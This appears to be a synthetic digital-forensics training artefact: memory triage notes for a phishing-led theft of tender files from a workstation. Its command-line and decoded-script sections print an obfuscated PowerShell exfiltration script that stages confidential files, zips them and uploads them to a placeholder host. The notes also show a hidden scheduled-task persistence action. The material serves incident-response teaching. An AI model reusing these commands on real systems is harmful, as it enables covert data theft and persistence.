@@ -1,0 +1,175 @@
+VOLATILITY3 / EDR MEMORY TRIAGE NOTES - SYNTHETIC TRAINING ARTEFACT
+Case ID: SMR-FOR26-0917
+Host: WS-LPATEL
+User: SMR\lpatel (lpatel@stmarysrenewables.co.uk)
+Memory image: WS-LPATEL_20260917.mem
+Capture completed: 17 Sep 2026 10:05:51 BST (09:05:51 UTC)
+Endpoint artefact timestamps in this file are BST (UTC+1) unless explicitly marked.
+
+IMPORTANT CONTEXT
+- The suspicious PowerShell process had been terminated by EDR before memory acquisition.
+- These notes combine surviving memory structures, EDR live-response output cached in memory, command-history remnants and selected strings.
+- Absence of a process from the final pslist output does not prove that it did not execute earlier.
+
+[1] PROCESS LIST - windows.pslist / correlated EDR cache
+PID   PPID  Start (BST)   Process               Image / Notes
+4     0     boot          System                C:\Windows\System32\ntoskrnl.exe
+676   4     07:56:03      smss.exe              C:\Windows\System32\smss.exe
+812   764   07:56:07      csrss.exe             C:\Windows\System32\csrss.exe
+924   764   07:56:08      wininit.exe            C:\Windows\System32\wininit.exe
+1012  924   07:56:09      services.exe           C:\Windows\System32\services.exe
+1056  924   07:56:09      lsass.exe              C:\Windows\System32\lsass.exe
+1440  1012  07:56:12      svchost.exe            C:\Windows\System32\svchost.exe
+2208  1012  08:03:44      explorer.exe           C:\Windows\explorer.exe
+3496  2208  08:07:11      OneDrive.exe           C:\Program Files\Microsoft OneDrive\OneDrive.exe
+4116  2208  08:09:32      OUTLOOK.EXE            C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+4680  4116  08:47:52      msedge.exe             C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+4728  4680  08:47:53      msedge.exe             Renderer child
+4860  4680  08:47:54      msedge.exe             Network service child
+5392  2208  08:10:28      Teams.exe              C:\Users\lpatel\AppData\Local\Microsoft\Teams\current\Teams.exe
+6124  2208  08:50:22      powershell.exe         TERMINATED by EDR at 09:38:17 BST; record recovered from EDR cache
+6212  6124  08:50:23      conhost.exe            TERMINATED; stale process object fragment
+6880  6124  09:09:12      7z.exe                 TERMINATED; command line recovered
+7044  1012  08:12:01      SearchIndexer.exe      C:\Windows\System32\SearchIndexer.exe
+7356  1012  08:18:46      MsMpEng.exe            Microsoft Defender
+8120  1012  08:35:05      WmiPrvSE.exe           C:\Windows\System32\wbem\WmiPrvSE.exe
+8424  2208  08:41:19      notepad.exe            C:\Windows\System32\notepad.exe
+
+[2] PROCESS TREE / PARENT-CHILD CORRELATION
+OUTLOOK.EXE (4116)
+  -> msedge.exe (4680) at 08:47:52 BST
+explorer.exe (2208)
+  -> powershell.exe (6124) at 08:50:22 BST  [EDR cached record]
+       -> conhost.exe (6212)
+       -> 7z.exe (6880) at 09:09:12 BST
+
+Analyst caution: explorer.exe as parent does not identify which user action launched PowerShell. Correlate with browser/download artefacts.
+
+[3] SELECTED COMMAND LINES - windows.cmdline / EDR cache
+3496 OneDrive.exe /background
+4680 msedge.exe --single-argument C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.lnk
+6124 powershell.exe -NoLogo -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand JABjAD0AJwBoAHQAdABwAHMAOgAvAC8AdABlAGwAZQBtAGUAdAByAHkALQBzAHkAbgBjAC4AZQB4AGEAbQBwAGwAZQAvAGEAcABpAC8AdgAyAC8AYwBoAGUAYwBrACcAOwAKACQAegA9ACIAJABlAG4AdgA6AEwATwBDAEEATABBAFAAUABEAEEAVABBAFwAVABlAG0AcABcAFMATQBSAF8AVABlAG4AZABlAHIAXwAyADAAMgA2AC0AMAA5AC0AMQA3AC4AegBpAHAAIgA7AAoAJAB1AD0AJwBoAHQAdABwAHMAOgAvAC8AdgBhAHUAbAB0AHMAaABhAHIAZQAtAGYAaQBsAGUAcwAuAGUAeABhAG0AcABsAGUALwB1AHAAbABvAGEAZAAvAHMAZQBzAHMAaQBvAG4ALwA0AGQAOABjADIAJwA7AAoAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBTAGUAYwBvAG4AZABzACAANAA1ADsACgBJAG4AdgBvAGsAZQAtAFcAZQBiAFIAZQBxAHUAZQBzAHQAIAAtAFUAcwBlAEIAYQBzAGkAYwBQAGEAcgBzAGkAbgBnACAALQBVAHIAaQAgACQAYwAgAHwAIABPAHUAdAAtAE4AdQBsAGwAOwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJAB6ACkAewBJAG4AdgBvAGsAZQAtAFIAZQBzAHQATQBlAHQAaABvAGQAIAAtAFUAcgBpACAAJAB1ACAALQBNAGUAdABoAG8AZAAgAFAAdQB0ACAALQBJAG4ARgBpAGwAZQAgACQAegAgAC0AQwBvAG4AdABlAG4AdABUAHkAcABlACAAJwBhAHAAcABsAGkAYwBhAHQAaQBvAG4ALwBvAGMAdABlAHQALQBzAHQAcgBlAGEAbQAnAH0A
+6880 7z.exe a -tzip "C:\Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip" "C:\Users\lpatel\AppData\Local\Temp\NSAE_work\*"
+8424 notepad.exe C:\Users\lpatel\Documents\meeting-notes.txt
+
+[4] DECODED POWERSHELL FRAGMENT - recovered from ScriptBlock cache
+$c='https://telemetry-sync.example/api/v2/check';
+$z="$env:LOCALAPPDATA\Temp\SMR_Tender_2026-09-17.zip";
+$u='https://vaultshare-files.example/upload/session/4d8c2';
+Start-Sleep -Seconds 45;
+Invoke-WebRequest -UseBasicParsing -Uri $c | Out-Null;
+if(Test-Path $z){Invoke-RestMethod -Uri $u -Method Put -InFile $z -ContentType 'application/octet-stream'}
+
+Additional recovered fragments:
+- Copy-Item "\\FILES-SRV1\NorthSea\Tender\NSAE_Tender_Pricing_v7.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Engineering\WTG_Cable_Route_RevC.dwg" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\PMO\Risk_Register_Internal.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Tender\Bid_Strategy_Notes.docx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Commercial\Supplier_Discount_Schedule.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Remove-Item "$env:LOCALAPPDATA\Temp\NSAE_work" -Recurse -Force   [command fragment only; execution not independently confirmed]
+
+[5] NETWORK CONNECTIONS - windows.netscan / cached socket records
+PID    Local endpoint             Remote endpoint              State / Notes
+4680   10.24.16.57:53301              198.51.100.77:443            CLOSED - secure-greengrid.example
+6124   10.24.16.57:53312              203.0.113.44:443             CLOSED - telemetry-sync.example
+6124   10.24.16.57:53405              203.0.113.44:443             CLOSED - repeated short TLS sessions
+6124   10.24.17.57:53408               203.0.113.44:443             CLOSED - record cached after wired isolation
+6124   10.24.16.57:53701              192.0.2.145:443              CLOSED - vaultshare-files.example
+6124   10.24.16.57:53722              192.0.2.145:443              CLOSED - second TLS session / resume candidate
+3496   10.24.16.57:53019              192.0.2.40:443               ESTABLISHED - corporate SharePoint/OneDrive service
+5392   10.24.16.57:53101              192.0.2.30:443               ESTABLISHED - Teams CDN
+
+[6] FILE / HANDLE ARTEFACTS - windows.filescan + EDR cache
+- C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.zip
+- C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.lnk
+- C:\Users\lpatel\AppData\Roaming\sync.ps1
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\NSAE_Tender_Pricing_v7.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\WTG_Cable_Route_RevC.dwg
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Risk_Register_Internal.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Bid_Strategy_Notes.docx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Supplier_Discount_Schedule.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip
+
+Archive metadata recovered from memory:
+  name=SMR_Tender_2026-09-17.zip
+  size=48,371,944 bytes
+  sha256=88b0f6d88be6e264f741728d8f0c60c3d0b581d3d50f5f9eaf2a2fa0a6c31f24
+  central-directory strings include five confidential filenames and one public PDF.
+
+[7] PERSISTENCE / CONFIGURATION ARTEFACTS
+A. Scheduled Task cache fragment:
+   Path: \Microsoft\Windows\Update\TelemetrySync
+   Action: powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\lpatel\AppData\Roaming\sync.ps1
+   Trigger: At logon of SMR\lpatel + repeat every 15 minutes for 4 hours
+   Created: 17 Sep 2026 08:54:11 BST
+   Status at capture: task object not present in live scheduler; EDR cache records deletion at 09:40:09 BST
+
+B. Registry Run entry (likely legitimate / compare before classifying):
+   HKCU\Software\Microsoft\Windows\CurrentVersion\Run\OneDrive
+   Value: "C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background
+   LastWrite: 04 Aug 2026 11:20:42 BST
+
+C. Registry MRU / RecentDocs:
+   Tender_Clarification_Viewer.zip
+   Tender_Clarification_Viewer.lnk
+   SMR_Tender_2026-09-17.zip
+
+[8] BROWSER / EMAIL STRINGS
+- file:///C:/Users/lpatel/AppData/Local/Microsoft/Windows/INetCache/Content.Outlook/.../Tender_Clarification_17Sep.html
+- https://secure-greengrid.example/review?ref=RNL-4821
+- https://secure-greengrid.example/d/Tender_Clarification_Viewer.zip
+- referrer=attachment://Tender_Clarification_17Sep.html
+- page-title="GreenGrid Secure Tender Review"
+- downloaded-file="C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.zip"
+- SmartScreen reputation: unknown / first-seen
+
+[9] TOKEN / SESSION STRINGS (SYNTHETIC - REDACT IN STUDENT REPORTS)
+- X-Upload-Session: 4d8c2-7f21-b9aa
+- Authorization: Bearer eyJ0cmFpbmluZyI6InN5bnRoZXRpYyJ9.<REDACTED>
+- Cookie: VSSESSID=training-redacted-value
+Analyst note: Tokens can be evidentially relevant but should not be reproduced unnecessarily in a report.
+
+[10] MALFIND / SUSPICIOUS MEMORY REGIONS
+- powershell.exe PID 6124: no live VAD available at capture because process terminated.
+- msedge.exe PID 4680: normal executable/private regions; no direct injected-code finding in selected scan.
+- WmiPrvSE.exe PID 8120: one RWX region flagged heuristically; hash maps to signed EDR sensor plugin in allow-list cache.
+Analyst caution: a heuristic hit is not equivalent to malicious injection.
+
+[11] TIMELINE FRAGMENTS (BST)
+08:47:52 - Outlook-associated HTML attachment opened; Edge launched.
+08:48:03 - Browser established TLS to secure-greengrid.example.
+08:49:11 - Tender_Clarification_Viewer.zip downloaded.
+08:50:22 - Suspicious powershell.exe started (EDR cached record).
+08:54:11 - TelemetrySync scheduled task created.
+08:55-09:04 - Several confidential files read from FILES-SRV1.
+09:09:12 - 7z.exe started to create SMR_Tender_2026-09-17.zip.
+09:11:33 - Archive creation recorded by EDR.
+09:13:17 - First large TLS upload flow to vaultshare-files.example (network source uses UTC 08:13:17).
+09:20:05 - DLP high-severity alert generated (network source uses UTC 08:20:05).
+09:31:02 - Wired switch port quarantined.
+09:32:25 - Wi-Fi lease renewed for the same workstation.
+09:38:17 - powershell.exe terminated by EDR operator.
+09:39:02 - sync.ps1 quarantined by EDR.
+09:40:09 - scheduled task removed by automated remediation.
+09:47:30 - EDR full network containment applied.
+10:02:14 - Memory acquisition started.
+10:05:51 - Memory acquisition completed.
+
+[12] ANALYST QUESTIONS / CAUTIONS
+- Which network sessions are best supported as C2, and which are routine business traffic?
+- Does the available evidence prove that the 48,371,944-byte archive was completely exfiltrated? State the strongest defensible conclusion and limitations.
+- Separate the suspicious TelemetrySync task from legitimate startup artefacts.
+- Account for the UTC/BST difference when building a consolidated timeline.
+- Consider how process termination, file quarantine and scheduled-task deletion before memory/disk acquisition affect evidential completeness.
+
+Suggested Volatility3 starting points:
+  windows.pslist
+  windows.pstree
+  windows.cmdline
+  windows.netscan
+  windows.filescan
+  windows.registry.hivelist
+  windows.registry.printkey
+  windows.malfind
+
+Training notice: This is a synthetic artefact; no live credentials, malware or external systems are present.
